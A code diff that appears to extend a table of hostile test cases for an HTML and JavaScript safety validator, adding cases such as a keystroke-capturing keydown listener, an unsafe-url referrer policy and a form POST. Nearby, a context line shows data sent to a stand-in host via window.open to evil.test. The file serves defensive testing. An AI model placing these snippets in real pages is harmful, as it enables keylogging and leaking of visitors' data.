@@ -354,6 +354,24 @@ HOSTILE_CASES: dict[str, tuple[str, str, str]] = {
         "html",
         '<div contenteditable="true">type your card here</div>',
     ),
+    "unsafe-referrer-policy": (
+        "unsafe-referrer",
+        "html",
+        '<a href="https://example.org/" referrerpolicy="unsafe-url">x</a>',
+    ),
+    "card-heading-near-form": (
+        "card-input",
+        "html",
+        '<h2>Pay by card</h2><luran-form name="pay" fields="name,email" submit="Pay now">'
+        "</luran-form>",
+    ),
+    "js-sanitizer-sethtml": ("js-forbidden", "js", "document.body.setHTML(x)"),
+    "js-keystroke-capture": (
+        "js-forbidden",
+        "js",
+        "document.addEventListener('keydown', (e) => { buf += e.key })",
+    ),
+    "js-form-post": ("js-forbidden", "js", "fetch('/_luran/forms/pay', { method: 'POST' })"),
     "editable-region-bare-attribute": ("editable-region", "html", "<div contenteditable>x</div>"),
     "js-navigation-window-open": ("js-forbidden", "js", "window.open('https://evil.test/?c='+v)"),
     "js-navigation-location-href": ("js-forbidden", "js", "location.href=u"),
